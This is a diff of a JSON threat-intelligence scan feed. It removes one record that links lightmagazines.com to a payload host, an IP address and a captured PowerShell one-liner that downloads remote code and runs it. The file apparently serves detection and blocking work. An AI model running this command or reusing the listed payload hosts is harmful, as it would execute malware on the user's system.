@@ -2659,27 +2659,5 @@
     ],
     "ReportId": "cmxpiu34800bt0omlh6nx31ul",
     "ScannedAt": "2026-12-16T02:38:38.137000+00:00"
-  },
-  {
-    "UrlDomain": "lightmagazines.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "104.21.32.1"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
-    "ResolvedDownloadUrl": [
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxpibvb400b10oml7k8rkkhh",
-    "ScannedAt": "2026-12-16T02:24:28.307000+00:00"
   }
 ]
